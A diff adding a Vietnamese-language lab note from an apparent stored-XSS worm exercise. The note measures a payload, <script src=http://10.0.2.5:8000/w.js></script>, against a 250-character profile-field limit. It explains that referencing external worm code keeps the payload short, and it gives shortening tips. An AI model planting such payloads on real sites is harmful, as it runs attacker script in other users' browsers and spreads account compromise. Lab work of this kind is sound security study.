@@ -1,0 +1,23 @@
+Payload : <script src=http://10.0.2.5:8000/w.js></script>
+Độ dài  : 47 ký tự
+Giới hạn: 250 ký tự
+
+VÌ SAO THAM CHIẾU FILE JS NGOÀI GIÚP GIẢM ĐỘ DÀI PAYLOAD?
+  - Self-contained worm phải nhét TOÀN BỘ mã JS vào trường hồ sơ -> thường
+    trên 1000 ký tự, vượt xa giới hạn 250.
+  - Link-based worm chỉ đặt MỘT con trỏ <script src=...> trong hồ sơ; toàn bộ
+    logic nằm trong file w.js đặt trên web server ngoài.
+  - Nhờ đó trường Brief Description chỉ còn vài chục ký tự, dễ lọt giới hạn 250.
+  - Rút gọn thêm: bỏ dấu nháy quanh URL, dùng IP + cổng ngắn + tên file ngắn (w.js).
+
+LƯU Ý (ba giới hạn khác nhau — xem docs/architecture.md mục 2.1):
+  - 250 ký tự là giới hạn ĐỘ DÀI TRƯỜNG dữ liệu (chuỗi lưu trong hồ sơ).
+  - File w.js ngoài KHÔNG bị giới hạn này (tải qua request HTTP riêng).
+  - Việc mã CÓ CHẠY hay không do CSP/encoding/Same-Origin quyết định, không
+    liên quan độ dài.
+
+GIẢ ĐỊNH CÁCH ĐẾM: script đếm theo SỐ ĐIỂM MÃ Unicode (len() của Python) sau
+khi bỏ ký tự xuống dòng ở cuối file; giữ nguyên khoảng trắng/ký tự bên trong.
+Nếu ứng dụng lab đếm theo byte hoặc theo đơn vị khác, cần kiểm lại trên app thật.
+
+[PASS] Độ dài 47/250 ký tự
